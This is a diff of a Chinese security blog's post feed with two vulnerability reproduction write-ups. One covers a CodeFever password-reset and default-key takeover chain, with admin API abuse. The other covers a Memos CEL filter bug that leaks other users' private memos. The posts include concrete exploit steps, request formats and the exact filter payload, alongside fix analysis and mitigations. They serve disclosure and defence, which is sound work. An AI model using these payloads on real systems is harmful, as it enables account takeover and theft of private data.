+<p><code>application/controllers/api/admin.php</code>  一共 19 个接口，全部只要求  <code>AUTH_TYPE_ADMIN_WEB_USER</code> 。逐个看下来，想拿仓库权限根本用不着找 RCE。</p>
+<ul>
+<li><code>POST /api/admin/resetPassword</code>   <code>&#123;user: &lt;u_key&gt;, password&#125;</code>  →  <code>updateUser($uKey, ['u_password' =&gt; md5(md5($password))])</code> ，不验旧密码。 <code>userList</code>  返回的  <code>id</code>  就是  <code>u_key</code> ，可改任意用户（包括仓库 owner）的密码。</li>
+<li><code>POST /api/admin/setAdministrator</code>  → 任意账号设 admin； <code>closeUserMFA</code>  → 关任意账号 2FA； <code>addUser</code>  → 建号并回明文初始密码。</li>
+<li><code>POST /api/admin/repositoryAddMember</code>  → 写  <code>repository_members</code> ，角色固定  <code>ROLE_GUEST</code> （只读）→ 全站私有仓库可读； <code>repositoryList</code>  列全站仓库。</li>
+<li><code>POST /api/admin/groupAddMember</code>  +  <code>setGroupOwner</code>  → 把账号设成组  <code>ROLE_OWNER</code> （组内仓库继承 OWNER 权限）→ 组下所有仓库的 owner 权到手。</li>
+</ul>
+<p>走一遍就是： <code>POST /api/admin/userList</code>  拿  <code>id</code> （u_key）和  <code>email</code>  →  <code>POST /api/admin/resetPassword</code>  改掉 owner 的密码 →  <code>POST /user/login</code>  用新密码登录 → 这个人的仓库、保护分支、成员权限全在手里。全程都是正常的管理 API，日志里看不出「入侵」。</p>
+<h2 id="写盘和命令执行点排查"><a class="anchor" href="#写盘和命令执行点排查">#</a> 写盘和命令执行点排查</h2>
+<p>能写盘的点只有一个： <code>POST /api/admin/config_post</code>  用  <code>yaml_emit_file()</code>  重写  <code>config.yaml</code> （array_merge 后整文件写）。能动的键是 host /ssh/allowRegister /email.{name,from}； <code>index.php</code>  里 config.yaml 在 env.yaml 之后加载， <code>define()</code>  不会覆盖已定义的  <code>YAML_MYSQL_*</code>  /  <code>YAML_SESSION_KEY</code> ，所以碰不到凭据。影响上限是  <code>YAML_HOST</code>  进邮件链接、webhook body 的 url、页面 dns-prefetch → 链接投毒 / HTML 注入，到 XSS 为止。</p>
+<p>命令执行那几个口子： <code>Command::run()</code>  用  <code>implode(' ')</code>  拼 shell，本身是个危险 API，但 PR #238/#239 之后 branch/tag/revision/filepath 都过了  <code>isBranchName()</code>  或  <code>escapeshellarg()</code> ，merge、blame、diff/log remote 这几处逐个核过，没漏。调度器  <code>codefever_schedule.php</code>  的  <code>exec()</code>  读的是  <code>application/config/schedule.php</code>  里写死的 crontab（1 条  <code>backend repository_webhook run</code> ），admin 改不了。git hooks 是  <code>misc/hooks</code>  的软链（pre-receive /update/post-receive → main），不可写。webhook 的  <code>WebhookTarget</code>  只放 public IP + DNS pin + 禁 redirect，SSRF 也堵死。头像上传文件名是 UUID、无扩展名，落  <code>file-storage/avatar</code> ，不在可执行目录。没有插件机制，也没有在线改模板的入口。</p>
+<h2 id="修复提交-21078db-改了哪些地方"><a class="anchor" href="#修复提交-21078db-改了哪些地方">#</a> 修复提交 21078db 改了哪些地方</h2>
+<p>补丁动了 36 个文件，+712 / −273。核心四处：</p>
+<ul>
+<li><code>application/libraries/service/Utility/TOTP.php</code>  整个删掉，重置码换成新的  <code>EmailCode</code>  类（一次性、落  <code>db_email_codes</code>  表）</li>
+<li><code>system/libraries/Session.php</code>  的 cookie 改成 aes-256-gcm + hkdf（ <code>hash_hkdf('sha256', key, 32, 'codefever-session-v1')</code> ，随机 nonce + tag）</li>
+<li>重置用的 session key 必须  <code>\A[0-9a-f]&#123;32&#125;\z</code> ，并且加了  <code>reset:</code>  前缀</li>
+<li>补了  <code>EmailCode</code>  相关的表与 fixture</li>
+</ul>
+<p>补丁之后，21 码重置、伪造 cookie、默认 token 三条路都断了。</p>
+<h2 id="各套环境实测数据汇总"><a class="anchor" href="#各套环境实测数据汇总">#</a> 各套环境实测数据汇总</h2>
+<ul>
+<li><strong>默认盐完整实例（环境 A）</strong>：21 个候选逐个 POST，第 3 条命中，code 0，51 ms 走完改密和 userList 200，吞吐 346 req/s</li>
+<li><strong>默认盐完整实例（环境 B，独立脚本）</strong>：第 1 条（532072）命中，0.43 s 登录成功，userList 200 可见  <code>root@codefever.cn</code>  admin</li>
+<li><strong>默认盐完整实例（二次核验）</strong>：第 1 条命中，0.43~0.86 s 完成改密登录，userList 200</li>
+<li><strong>官方镜像实例</strong>：用默认 session.key 生成 608 字节 cookie 请求 userList 返回 200 和全站用户列表，改密后旧密码失效、新密码可登；默认 gateway.token 能过 APIAuth 进入 handler</li>
+<li><strong>默认占位符实例（5045eab，端口 18003）</strong>：保留模板占位符的 env.yaml 上，session.key 伪造和 gateway.token 两条路径均复验通过</li>
+<li><strong>最小 mock（原版 TOTP.php）</strong>：未知邮箱返回 code 4，错码返回 code 8，第 1 条候选命中 code 0，改密返回 0 并成功登录</li>
+<li><strong>PHP 7.4 函数级测试</strong>：实跑原版 TOTP.php，2,000 个样本 mod 4 全为 0，21/21 与 Python 实现一致</li>
+<li><strong>随机盐靶场（ <code>php -S</code>  单进程）</strong>：逐次 POST，第 17,292 次命中，耗时 60.23 秒，速率 287 req/s</li>
+<li><strong>随机盐靶场（10 轮打乱顺序）</strong>：中位 6,668 次（12.1 s）、平均 10,821 次（19.1 s）、最坏 33,655 次（58.6 s），吞吐 568 req/s</li>
+<li><strong>Python 独立复刻（模拟 64 位回绕）</strong>：3,000 个时间戳全部  <code>%4==0</code> ，去重后 2,986 个，21/21 与 PHP 输出一致</li>
+</ul>
+<p>需要补充说明两点：第一套完整实例的  <code>env.yaml</code>  里把  <code>session.key</code>  改成了随机值，所以用默认 key 解真实 cookie 得到的是乱码；随后在保留默认占位符的 5045eab 实例（端口 18003）上补做了完整验证，两条链都通过了。另外在随机盐测试里，10 轮中位 6,668 次、平均 10,821 次（568 req/s，约 19 秒），以及  <code>php -S</code>  单进程单轮的 17,292 次（60.23 秒，287 req/s），都落在理论期望 11,905 次附近。</p>
+<h2 id="受影响的部署范围"><a class="anchor" href="#受影响的部署范围">#</a> 受影响的部署范围</h2>
+<p>CodeFever Community 是开源的 Git 托管平台（PHP + CodeIgniter，支持 Docker 一键部署， <code>pgyer/codefever-community-lite</code> ）。按 README 的 docker-compose 启动后如果不修改  <code>env.yaml</code> ，就会落入默认配置状态， <code>install.sh</code>  末尾的四条 echo 是唯一的提醒。默认只暴露 web 80 和 ssh 22 两个端口，上述所有路径从 web 端口就能触发，不需要碰 22。</p>
+<h2 id="公开资料里没提到的部分"><a class="anchor" href="#公开资料里没提到的部分">#</a> 公开资料里没提到的部分</h2>
+<p>整理时搜了一圈公开信息，外网目前只有 GHSA-gx24-chx3-86w3、NVD，以及 securityonline、stackflag、cve.now、thehackerwire、tldrdailynews 和 <span class="exturl" data-url="aHR0cDovL2tyaXB0YS5iaXo=">kripta.biz</span> 等聚合站的转述（多数读起来像自动摘要）；GitHub 代码搜索没看到 160227 的 PoC，先知和 FreeBuf 也暂时没有相关文章。</p>
+<p>另外有两条容易混淆的问题需要区分开：同一项目的 GHSA-gm6r-qvxv-8vf6（commit  <code>2c86ec4</code>  之前的 OS command injection）是另一个漏洞；CodeIgniter URI sanitizer 相关的任意文件读取 gist 也和这里无关。</p>
+<p>本文补充的实测内容主要集中在默认  <code>session.key</code>  伪造（含 608 / 668 / 876 三种长度复刻）、默认  <code>gateway.token</code>  访问内部接口、admin 管理 API 的接管方式、 <code>config.yaml</code>  写盘边界，以及各处命令执行点的核对结果。</p>
+<h2 id="复现步骤与常见坑"><a class="anchor" href="#复现步骤与常见坑">#</a> 复现步骤与常见坑</h2>
+<ol>
+<li>起 5045eab 的 CodeFever 镜像，按默认  <code>env.yaml</code> （不改  <code>totp.salt</code> ）。</li>
+<li>写脚本算 21 个候选码： <code>hashInput = sha256(md5(email) . md5(salt))</code> ， <code>genTotp</code>  照抄上面的  <code>&lt;&lt; 2</code>  循环， <code>trimTotp</code>  取  <code>% 10^6</code>  补零；窗口 -10..+10。</li>
+<li>循环  <code>POST /user/resetPassword</code> （form-urlencoded： <code>email=root@codefever.cn&amp;emailCode=&lt;候选&gt;</code> ），看  <code>code</code> ：4 = 账号不存在，8 = 码错，0 = 命中并拿  <code>redirect</code>  里的  <code>key</code> 。</li>
+<li><code>POST /user/resetPassword</code> ： <code>mode=reset&amp;key=&lt;key&gt;&amp;password=&lt;新密码&gt;</code>  → code 0。</li>
+<li><code>POST /user/login</code> ： <code>email=root@codefever.cn&amp;password=&lt;新密码&gt;</code>  → 登录成功； <code>POST /api/admin/userList</code> （带  <code>Accept: application/json</code> 、 <code>Content-Type: application/json</code> 、 <code>Codefever-End-Env: codefever-app</code> ）→ 200。</li>
+</ol>
+<p>排查时容易踩的坑：</p>
+<ul>
+<li><code>/api/*</code>  的 POST 除了  <code>Codefever-End-Env: codefever-app</code> ，还要  <code>Accept: application/json</code>  和  <code>Content-Type: application/json</code> ，少一个就返回 403。</li>
+<li><code>/user/resetPassword</code>  和  <code>/user/login</code>  是 form-urlencoded，不是 JSON。</li>
+<li>cookie 名是  <code>codefever_community</code> ，不是 CI 默认的  <code>ci_session</code> 。</li>
+<li>第一套完整实例里  <code>session.key</code>  被换成了随机值，拿默认 key 生成的 cookie 会直接 403。这说明伪造链的前提确实是「没改默认占位符」。</li>
+<li>内部接口是 GET + JSON body（ <code>hooks</code>  是 POST + JSON body）。</li>
+<li>走 CF 隧道测出来的速率（2.4 req/s）没有参考价值，测改盐爆破耗时要在 localhost 上跑。</li>
+</ul>
+<h2 id="排查与修复建议"><a class="anchor" href="#排查与修复建议">#</a> 排查与修复建议</h2>
+<ul>
+<li>升级到 21078db 之后的版本（PR #240）。</li>
+<li>检查  <code>env.yaml</code> ： <code>session.key</code> 、 <code>gateway.token</code> 、 <code>totp.salt</code>  只要还是  <code>env.template.yaml</code>  里的占位符（ <code>&lt;session_key&gt;</code> 、 <code>&lt;codefever_community_api_token&gt;</code> 、 <code>&lt;totp_salt_for_codefever&gt;</code> ），就等于没配置过。</li>
+<li>日志里筛查  <code>resetPassword</code>  连续出现的 4/8 响应，21 次以内的密集重试很可能是这条重置链。</li>
+<li>在 nginx 里把  <code>/apiv1/internal/*</code>  限制为仅 127.0.0.1 可访问，至少确认  <code>gateway.token</code>  已经替换成随机值。</li>
+</ul>
+<h2 id="时间线与测试环境"><a class="anchor" href="#时间线与测试环境">#</a> 时间线与测试环境</h2>
+<p>12-25 17:07（+0800）PR #240 合并（ <code>21078db</code> ）；12-27 凌晨 03:00 开始分析，03:10 得出 PHP 7.4 下的 TOTP 分布数据，03:40 完成源码核对和最小 mock 验证，04:00 在完整实例上跑通重置链（51 ms），04:10 在另一套独立环境复现成功（0.43 s），04:20 在官方镜像上验证 session 伪造与 gateway.token，04:40 在 5045eab 默认配置实例上确认三条链全部可稳定复现。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798316190469-zhtga-cf_fig3_timeline.png?v=10" alt="实测时间线：完整实例上 51 ms 从 code 4 走到 admin API" /></p>
+<p>环境：Debian 13 / PHP 7.4 与 PHP 8.4 各一套、MySQL、Docker；CodeFever 5045eab（漏洞版）与 21078db（修复版）。</p>
+<h2 id="顺带记录的几处实现细节"><a class="anchor" href="#顺带记录的几处实现细节">#</a> 顺带记录的几处实现细节</h2>
+<ul>
+<li><code>TOTP_REFRESH_INTERVAL</code>  是 30 秒，不要和「码值是 4 的倍数」看混成 4 分钟。</li>
+<li>码的比较是  <code>===</code>  严格字符串比较， <code>trimTotp</code>  用  <code>sprintf(&quot;%'.06u&quot;)</code>  补零，像  <code>532072</code>  或带前导零的码都要原样传。</li>
+<li>TOTP 的输入取自 POST 里的 email 字符串，必须和库里的  <code>u_email</code>  完全一致。</li>
+<li><code>resetPassword</code>  的 GET 分支会对  <code>key</code>  做  <code>^[0-9a-f]&#123;32&#125;$</code>  校验，但 POST 的  <code>mode=reset</code>  分支没做校验，直接  <code>session_get($key)</code> 。</li>
+<li><code>session_set()</code>  用的是 PHP 原生  <code>session_start()</code>  的  <code>$_SESSION</code> ，和 CI 的 cookie session 互不相干，所以伪造 cookie 和重置链互不影响。</li>
+<li><code>admin/config_post</code>  的  <code>yaml_emit_file</code>  会重写整个 config.yaml，其它键通过 array_merge 保留。</li>
+<li>内部接口是 GET + JSON body： <code>/apiv1/internal/authSSH</code> 、 <code>authHTTP</code> 、 <code>searchPublicKey</code>  都是  <code>_get</code>  方法，参数却从 JSON body 解析； <code>hooks</code>  是 POST，同样传 JSON body。</li>
+<li>默认占位符实例里  <code>session.key</code>  一旦换成随机值，拿默认 key 解密出来的 cookie 就是乱码，伪造 cookie 的前提始终是没改过  <code>env.yaml</code> 。</li>
+</ul>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-160227</tag>
+        <tag>CodeFever</tag>
+        <tag>TOTP</tag>
+        <tag>session</tag>
       </tags>
   </entry>
   <entry>
@@ -2555,11 +2555,77 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞复现</tag>
         <tag>RCE</tag>
+        <tag>漏洞复现</tag>
         <tag>CVE-2026-160222</tag>
         <tag>kotori</tag>
         <tag>InfluxDB</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Memos 的 CEL 过滤器折叠掉条件却留下绑定参数，别人的私有 memo 被列了出来</title>
+    <url>/2026/12/28/memos-160951-cel-filter-fold-placeholder-shift/</url>
+    <content><![CDATA[<h2 id="一条-filter-折掉了-sql参数却留了下来"><a class="anchor" href="#一条-filter-折掉了-sql参数却留了下来">#</a> 一条 filter 折掉了 SQL，参数却留了下来</h2>
+<p>10 月 22 日的提交 008dded（fix (filter): drop the bind arguments of folded operands）随 Memos 26.10.0 发布，对应 CVE-2026-160951（GHSA-5jrj-rprx-q6mh），影响 0.25.2 到 26.10.0 之前的版本。问题出在 filter 包的渲染层：CEL 表达式里的  <code>|| true</code>  被折叠成恒真之后，那一段 SQL 片段被丢掉了，但渲染过程中通过 addArg () 写进 r.args 的绑定值没有跟着回滚。最终拿到的 Statement 里，SQL 只有 1 个  <code>?</code> ，Args 却带着 4 个值。</p>
+<p>上层把这些值原样拼进 ListMemos 的 args，SQLite 按位置绑定，多出来的 3 个值把  <code>memo</code> . <code>row_status</code>  和访问检查里的  <code>access_user.id</code> 、 <code>memo</code> . <code>creator_id</code>  依次顶偏。一个普通用户发一条带 3 个  <code>|| true</code>  的 filter，就能把别人的 PRIVATE memo 列出来。</p>
+<a id="more"></a>
+<h2 id="折叠只丢-sql没丢参数"><a class="anchor" href="#折叠只丢-sql没丢参数">#</a> 折叠只丢 SQL，没丢参数</h2>
+<p>filter 包把 CEL 表达式解析成语法树，再交给 renderer.renderCondition 递归渲染成 SQL 片段。比较节点会调用 addArg () 把字面量写进 r.args 并返回一个  <code>?</code> ，逻辑节点用 combineAnd /combineOr 合并左右两段。</p>
+<p>v0.31.0 的 filter/render.go 里，combineOr 开头是这样：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="title">combineOr</span><span class="params">(left, right renderResult)</span> <span class="title">renderResult</span></span> &#123;</span><br><span class="line">	<span class="keyword">if</span> left.trivial || right.trivial &#123;</span><br><span class="line">		<span class="keyword">return</span> renderResult&#123;trivial: <span class="literal">true</span>&#125;</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> left.unsatisfiable &#123;</span><br><span class="line">		<span class="keyword">return</span> right</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> right.unsatisfiable &#123;</span><br><span class="line">		<span class="keyword">return</span> left</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">return</span> renderResult&#123;</span><br><span class="line">		sql: fmt.Sprintf(<span class="string">&quot;(%s OR %s)&quot;</span>, left.sql, right.sql),</span><br><span class="line">	&#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>visibility == &quot;NORMAL&quot; || true</code>  渲染完左侧的比较后，右边是常量 true，combineOr 直接返回 trivial，SQL 片段没了；r.args 里已经躺着 addArg (&quot;NORMAL&quot;) 写进去的值。表达式继续往上合，最外层只剩  <code>visibility == &quot;PRIVATE&quot;</code>  那条比较的 SQL，args 却是按书写顺序攒下来的 4 个值。Render () 收尾时只按 trivial 与否决定返回空串还是片段，从头到尾没有检查过  <code>?</code>  的个数和 args 的长度是否一致。</p>
+<p>validateMemoFilterForUser 会先用同一个引擎 Compile 一遍并 Render 一次，再检查 filter 里引用的 space 名有没有权限。这一步只看语法和 space 引用，不比对占位符数量，所以这样的 filter 一路通过，不会返回 400。</p>
+<p>用 go test 直接调 CompileToStatement，打印出来是这样：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">FILTER: visibility == &quot;PRIVATE&quot; &amp;&amp; (visibility == &quot;NORMAL&quot; || true) &amp;&amp; (creator_id == 1 || true) &amp;&amp; (creator_id == 2 || true)</span><br><span class="line">  SQL : `memo`.`visibility` = ?</span><br><span class="line">  ARGS: []interface &#123;&#125;&#123;&quot;PRIVATE&quot;, &quot;NORMAL&quot;, 1, 2&#125; (len=4, placeholders=1)</span><br></pre></td></tr></table></figure>
+<p>GHSA 给的受影响范围从 0.25.2 开始。0.25.2 的源码里，这段渲染代码还在 plugin/filter 包里，plugin/filter/render.go 第 474 行的 combineOr 是同一句  <code>if left.trivial || right.trivial &#123; return renderResult&#123;trivial: true&#125; &#125;</code> ，折叠时同样不回收已经写进 args 的值。这里没有单独跑 0.25.2 的实例，版本范围以 GHSA 为准，下面所有实测都在 0.31.0 和 26.10.0 上做。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490482903-usf8c-fig1_fold.png?v=3" alt="折叠：SQL 被丢掉，args 还留着" /></p>
+<h2 id="多出来的-3-个值顶到了哪里"><a class="anchor" href="#多出来的-3-个值顶到了哪里">#</a> 多出来的 3 个值顶到了哪里</h2>
+<p>filter/helpers.go 的 AppendConditions 对每个 filter 调 CompileToStatement，把 stmt.SQL 拼进 where，再把 stmt.Args 整个 append 进 args。SQLite 的  <code>?</code>  按出现顺序从 1 开始编号，filter 片段之后还有两类占位符：</p>
+<ul>
+<li>ListMemos 自己加的  <code>memo</code> . <code>row_status</code>  = ?（store/db/sqlite/memo.go 第 158 行）；</li>
+<li>访问检查 sqliteMemoAccessPredicate（store/db/sqlite/memo_access.go 第 12 行），里面有 4 个  <code>?</code> ：access_user.id、PRIVATE 子句的 memo.creator_id、space_member.user_id，以及 validState 里的 memo.creator_id。</li>
+</ul>
+<p>不带折叠算子时，args 是 [filter 参数，&quot;NORMAL&quot;, 3, 3, 3, 3]（3 是调用者自己的 id），PRIVATE 子句永远指向调用者。带上 3 个折叠算子后，实际绑定变成：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">#  值                  占位符                          结果</span><br><span class="line">1  &quot;PRIVATE&quot;           filter 的 ?                      过滤条件，照常成立</span><br><span class="line">2  &quot;NORMAL&quot;            memo.row_status = ?              恰好是 API 本来要传的值</span><br><span class="line">3  1                   access_user.id = ?               任意存在的用户 id 都行（这里填 admin）</span><br><span class="line">4  2                   memo.creator_id = ?（PRIVATE）   填 bob 的 id，PRIVATE 子句成立</span><br><span class="line">5  &quot;NORMAL&quot;（API 的）  space_member.user_id = ?          memo 是 PRIVATE，这个分支不生效</span><br><span class="line">6  3（第一个 access 参数） validState 的 creator_id = ?  还是调用者自己</span><br><span class="line">7  3,3,3               没有对应占位符                   被 SQLite 忽略</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798491340464-nc5x2-fig2_shift.png?v=6" alt="错位：多出来的值顶进了访问检查的占位符" /></p>
+<h2 id="本地跑一遍"><a class="anchor" href="#本地跑一遍">#</a> 本地跑一遍</h2>
+<p>环境 A 是从 v0.31.0 标签编译的 memos 二进制，SQLite 驱动，监听 127.0.0.1:5231。库里有三个账号：admin（id=1）、bob（id=2）、carol（id=3），bob 写了一条 PRIVATE memo。</p>
+<p>carol 不带 filter 的列表是空的：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/v1/memos?pageSize=50</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:5231</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer &lt;carol 的 accessToken&gt;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;memos&quot;:[],&quot;nextPageToken&quot;:&quot;&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>把 filter 换成下面这串（URL 编码后放进 query）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">visibility == &quot;PRIVATE&quot; &amp;&amp; (visibility == &quot;NORMAL&quot; || true) &amp;&amp; (creator_id == 1 || true) &amp;&amp; (creator_id == 2 || true)</span><br></pre></td></tr></table></figure>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/v1/memos?pageSize=50&amp;filter=visibility%20%3D%3D%20%22PRIVATE%22%20%26%26%20%28visibility%20%3D%3D%20%22NORMAL%22%20%7C%7C%20true%29%20%26%26%20%28creator_id%20%3D%3D%201%20%7C%7C%20true%29%20%26%26%20%28creator_id%20%3D%3D%202%20%7C%7C%20true%29</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:5231</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer &lt;carol 的 accessToken&gt;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;memos&quot;:[&#123;&quot;name&quot;:&quot;memos/Lkb9cv6YQw3XkfqkrE3gx2&quot;,&quot;state&quot;:&quot;NORMAL&quot;,&quot;creator&quot;:&quot;users/bob&quot;,&quot;createTime&quot;:&quot;2026-12-28T20:27:59Z&quot;,&quot;updateTime&quot;:&quot;2026-12-28T20:27:59Z&quot;,&quot;content&quot;:&quot;bob private: the vault code is 8823-4471&quot;,&quot;visibility&quot;:&quot;PRIVATE&quot;,&quot;tags&quot;:[],&quot;pinned&quot;:false,...&#125;],&quot;nextPageToken&quot;:&quot;&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>环境 B 用官方 0.31.0 linux_amd64 release 二进制、另一份 SQLite 库（端口 15235）独立复跑：alice（id=1）、bob（id=2）、carol（id=3），bob 有一条 PRIVATE 的 bob-private-secret-CANARY-160951 和一条 PUBLIC 的 bob-public-note。carol 不带 filter 时只看到 PUBLIC 那条，带上同一个 filter 后返回的是  <code>memos/mpp4hL4UL7oXQA5y5iHfVy</code> ，content 正是那条 PRIVATE 的 canary。</p>
+<h2 id="算子数-用户-id-和另外两个入口"><a class="anchor" href="#算子数-用户-id-和另外两个入口">#</a> 算子数、用户 id 和另外两个入口</h2>
+<ul>
+<li>折叠算子个数：k=1（1 个  <code>|| true</code> ）和 k=2 都返回 0 条，k=3 才返回 1 条。多出来的值要顶过 filter 自己的  <code>?</code>  和 row_status 的  <code>?</code> ，才轮得到 access_user.id 和 memo.creator_id。 <code>|| true</code>  不是唯一能折叠的写法， <code>&amp;&amp; false</code> 、 <code>!false</code>  也会走 combineAnd /combineOr 的同一条分支； <code>visibility == &quot;NORMAL&quot;</code>  这种折叠掉但带字符串参数的比较，只是为了让第 2 个值恰好是 row_status 需要的 NORMAL。</li>
+<li>第 3 个参数不需要是攻击者自己的 id。access_user 那个 EXISTS 只要求 id 存在且 row_status 为 NORMAL，填 admin 的 1 照样通过。第 4 个参数是受害者 id，可以枚举：把 creator_id 依次填 1、2、3、4，只有 2 返回 1 条，其余都是 0。</li>
+<li>6 个占位符的全貌：ListMemos 这条 SQL 上带 filter 的  <code>?</code>  一共 6 个，依次是 filter 自己的 visibility、row_status、access_user.id、PRIVATE 分支的 creator_id、space_member.user_id、validState 的 creator_id（store/db/sqlite/memo.go 第 125、158、177 行，store/db/sqlite/memo_access.go 第 29、22、27、42 行）。filter 后面 API 固定追加 5 个参数（row_status 的 &quot;NORMAL&quot; 和访问检查的 4 个调用者 id），所以算子数决定能顶到第几个占位符：k=3 顶到 PRIVATE 的 creator_id，k=5 时 6 个占位符全部由 filter 里的字面量决定。k=1 到 k=5 每一档的 filter 和返回条数整理在 shift_matrix.json 里。</li>
+<li>k=5 读归档 memo：第 2 个值填 &quot;ARCHIVED&quot;，k=5 的 filter 返回了 bob 的 ARCHIVED PRIVATE memo（state 是 ARCHIVED）。同一个写法 k=4 返回 0，因为第 6 个占位符那时落在访问检查自己的参数上，validState 的  <code>row_status = 'NORMAL' OR (row_status = 'ARCHIVED' AND creator_id = ?)</code>  过不去；把最后一个值换成 3 也返回 0，validState 的 creator_id 必须指向受害者本人。</li>
+<li>k=5 读没加入的 space：bob 在一个 space 里发了一条 visibility=SPACE 的 memo，carol 不是成员。baseline 下 visibility == &quot;SPACE&quot; 返回 0 条；k=5 的 filter 把第 5 个值填 bob 的 2，返回 1 条，正文直接出来。</li>
+<li>这两条 k=5 的 filter 在 26.10.0 上都是 200  <code>&#123;&quot;memos&quot;:[]&#125;</code> 。</li>
+<li>同样的错位也影响 /api/v1/users:stats?filter=...。carol 调它，返回了 users/bob/stats，totalMemoCount=1，memoCreatedTimestamps 是 2026-12-28T20:27:59Z。这个接口不带正文，但计数和时间戳出来了。</li>
+<li>附件列表不受影响。ListAttachments 的 where 里  <code>attachment</code> . <code>creator_id</code>  = ? 排在 filter 前面，第一个参数永远是调用者自己，移位之后这个条件仍然成立，只能看到自己的附件。user 表只出现在 EXISTS 子查询里（比较 id 和 row_status 两列），token 也不在这条 SQL 里，SELECT 列表固定为 memo 的字段。</li>
+</ul>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490495139-c4cgk-fig4_chain.png?v=3" alt="调用链与受影响入口" /></p>
+<h2 id="26100-的修复"><a class="anchor" href="#26100-的修复">#</a> 26.10.0 的修复</h2>
+<p>008dded 在 filter/render.go 里加了三处：Render 开头先 foldConstants，把  <code>|| true</code>  这类恒真分支在渲染前就折成常量；渲染完再走 checkPlaceholderParity， <code>?</code>  的个数和 args 的长度对不上直接返回错误  <code>filter rendered %d placeholders for %d arguments</code> ；折叠过的子树不会再把 args 带上来。</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="params">(r *renderer)</span> <span class="title">Render</span><span class="params">(cond Condition)</span> <span class="params">(Statement, error)</span></span> &#123;</span><br><span class="line">	cond = foldConstants(cond)</span><br><span class="line">	<span class="keyword">if</span> c, ok := cond.(*ConstantCondition); ok &#123;</span><br><span class="line">		<span class="keyword">if</span> c.Value &#123;</span><br><span class="line">			<span class="keyword">return</span> Statement&#123;SQL: <span class="string">&quot;&quot;</span>, Args: []any&#123;&#125;&#125;, <span class="literal">nil</span></span><br><span class="line">		&#125;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;SQL: <span class="string">&quot;1 = 0&quot;</span>, Args: []any&#123;&#125;&#125;, <span class="literal">nil</span></span><br><span class="line">	&#125;</span><br><span class="line"></span><br><span class="line">	result, err := r.renderCondition(cond)</span><br><span class="line">	<span class="keyword">if</span> err != <span class="literal">nil</span> &#123;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;&#125;, err</span><br><span class="line">	&#125;</span><br><span class="line">	args := r.args</span><br><span class="line">	<span class="keyword">if</span> args == <span class="literal">nil</span> &#123;</span><br><span class="line">		args = []any&#123;&#125;</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> err := checkPlaceholderParity(result.sql, args, r.dialect, r.placeholderOffset); err != <span class="literal">nil</span> &#123;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;&#125;, err</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">return</span> Statement&#123;SQL: result.sql, Args: args&#125;, <span class="literal">nil</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>008dded 同时补了 filter/render_test.go 和 store/test/memo_access_test.go 的用例：TestRenderFoldedOperandsDropTheirArgs 固定折叠后参数要清空，TestCheckPlaceholderParityRejectsMismatch 固定计数对不上要报错，TestMemoAccessScopeIgnoresFoldedFilterOperands 用  <code>(creator_id == %d || true) &amp;&amp; visibility == &quot;PUBLIC&quot;</code>  这种写法验证访问检查不再被顶偏。</p>
+<p>同一个 filter 在 26.10.0 上编译出来只剩 1 个参数（ <code>[&quot;PRIVATE&quot;]</code> ），同一个请求返回  <code>&#123;&quot;memos&quot;:[]&#125;</code> ； <code>/api/users/bob:getStats</code>  的 totalMemoCount 也回到 0。顺带一句，26.10.0 把 /api/v1 的 REST 网关移除了，路径换成了 /api/memos 和 /api/users/...，上面的对照请求是按新路径发的。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798491344552-hz2io-fig3_compare.png?v=6" alt="修复前后与算子数边界" /></p>
+<h2 id="修法"><a class="anchor" href="#修法">#</a> 修法</h2>
+<p>根子在折叠节点只改了 SQL 的返回值，没有管已经写进 r.args 的副作用。两条路可以堵：折叠时把 args 一起回滚，或者在 Render 出口加一层占位符计数校验。008dded 两条都做了，前者让参数从一开始就不会多出来，后者兜住以后新加的渲染分支。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-160951</tag>
+        <tag>Memos</tag>
+        <tag>CEL</tag>
+        <tag>SQLite</tag>
       </tags>
   </entry>
   <entry>
@@ -3487,8 +3553,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞复现</tag>
         <tag>RCE</tag>
